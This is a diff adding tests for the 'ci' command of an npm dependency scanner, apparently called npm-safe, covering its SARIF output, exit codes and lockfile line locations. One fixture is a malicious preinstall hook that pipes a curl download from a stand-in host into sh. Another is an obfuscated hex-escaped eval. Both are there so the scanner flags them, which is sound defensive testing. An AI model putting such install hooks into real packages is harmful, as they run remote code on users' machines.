@@ -49,6 +49,94 @@ function runCi(dir: string, args: string[] = [], packages: Record<string, Fixtur
 }
 
 describe('CLI ci (offline registry fixtures)', () => {
+  it('points SARIF to the dependency declaration without publishing source or absolute paths', () => {
+    const fixture = metadata('a', ['1.0.0'], {
+      manifest: { scripts: { preinstall: 'curl https://private-marker.invalid/script | sh' } },
+    });
+    project({}, dir => {
+      const input = ['{', '  "info": [{"alias":"a"}],', '  "dependencies": {',
+        '    "chalk": "^4",', '    "ali\\u0061s": "npm:a@1.0.0"', '  }', '}'];
+      writeFileSync(path.join(dir, 'package.json'), input.join('\r\n'));
+      const flags = ['--fail-level', 'unknown'];
+      const result = runCi(dir, [...flags, '--sarif'], { a: fixture });
+      const json = runCi(dir, [...flags, '--json'], { a: fixture });
+      assert.equal(result.status, 2, result.stderr);
+      assert.equal(result.status, json.status);
+      const { version, runs: [run] } = JSON.parse(result.stdout);
+      assert.equal(version, '2.1.0');
+      assert.equal(run.tool.driver.name, 'npm-safe');
+      assert.equal(run.properties.failed, true);
+      assert.equal(run.results.length, 1);
+      const [alert] = run.results;
+      assert.equal(alert.level, 'error');
+      assert.equal(alert.ruleId, 'npm-safe/critical');
+      assert.ok(run.tool.driver.rules.some((r: { id: string }) => r.id === alert.ruleId));
+      assert.equal(alert.properties.package, 'a@1.0.0');
+      assert.deepEqual(alert.properties.blockingReasons, JSON.parse(json.stdout).packages[1].blockingReasons);
+      assert.deepEqual(alert.locations[0].physicalLocation, { artifactLocation: { uri: 'package.json' }, region: { startLine: 5 } });
+      assert.doesNotMatch(result.stdout, /private-marker|curl |npm-safe-ci-|codeSnippet|registry\.npmjs/);
+    });
+  });
+
+  it('keeps incomplete cached checks blocking and distinguishes missing packages and scan errors', () => {
+    project({ dependencies: { a: '1.0.0', missing: '1.0.0', b: '9.0.0' } }, dir => {
+      assert.equal(runCi(dir, ['--deep', '--json']).status, 2);
+      const result = runCi(dir, ['--sarif']);
+      assert.equal(result.status, 2);
+      const [{ results }] = JSON.parse(result.stdout).runs;
+      assert.deepEqual(results.map((r: { ruleId: string }) => r.ruleId),
+        ['npm-safe/incomplete', 'npm-safe/unavailable', 'npm-safe/scan-error']);
+      assert.doesNotMatch(result.stdout, /no published version matching|npm-safe-ci-/);
+    });
+  });
+
+  it('keeps advisory-level review separate from a failing gate and emits a clean empty run', () => {
+    project({}, dir => {
+      const clean = runCi(dir, ['--sarif']);
+      assert.equal(clean.status, 0);
+      assert.deepEqual(JSON.parse(clean.stdout).runs[0].results, []);
+      writeFileSync(path.join(dir, 'package.json'), JSON.stringify({ dependencies: { a: '*' } }));
+      const fixture = { a: metadata('a', ['1.0.0'], { readme: 'eval("\\x48\\x65\\x6c\\x6c\\x6f")' }) };
+      const warn = runCi(dir, ['--sarif'], fixture);
+      assert.equal(warn.status, 0, warn.stderr);
+      assert.equal(JSON.parse(warn.stdout).runs[0].results[0].level, 'warning');
+      const block = runCi(dir, ['--sarif', '--fail-level', 'suspicious'], fixture);
+      assert.equal(block.status, 2);
+      assert.equal(JSON.parse(block.stdout).runs[0].results[0].level, 'error');
+    });
+  });
+
+  it('rejects two output formats before starting a scan', () => {
+    project({ dependencies: { a: '*' } }, dir => {
+      for (const flags of [['ci', '--json'], ['--json', 'ci']]) {
+        const result = runCli([...flags, '--dir', dir, '--sarif']);
+        assert.equal(result.status, 1);
+        assert.deepEqual(result.requests, []);
+        assert.equal(result.stdout, '');
+      }
+    });
+  });
+
+  it('uses the selected installation key and line in every package-lock format', () => {
+    for (const lockfileVersion of [1, 2, 3]) {
+      const tree = lockfileVersion === 1 ? { dependencies: { a: { version: '1.0.0', requires: { absent: '*' },
+        dependencies: { absent: { version: '1.0.0' } } } } }
+        : { packages: { '': {}, 'node_modules/a': { version: '1.0.0', dependencies: { absent: '*' } },
+          'node_modules/a/node_modules/absent': { version: '1.0.0' } } };
+      project({ dependencies: { a: '*' } }, dir => {
+        const text = JSON.stringify({ lockfileVersion, ...tree }, null, 2);
+        const line = text.split('\n').findIndex(s => s.includes('absent": {')) + 1;
+        writeFileSync(path.join(dir, 'package-lock.json'), text);
+        const result = runCi(dir, ['--lockfile', '--prod', '--sarif']);
+        assert.equal(result.status, 2, result.stderr);
+        const [alert] = JSON.parse(result.stdout).runs[0].results;
+        assert.equal(alert.properties.package, 'absent@1.0.0');
+        assert.deepEqual(alert.locations[0].physicalLocation,
+          { artifactLocation: { uri: 'package-lock.json' }, region: { startLine: line } });
+      });
+    }
+  });
+
   it('fails when no package.json exists', () => {
     const dir = mkdtempSync(path.join(os.tmpdir(), 'npm-safe-ci-empty-'));
     try {
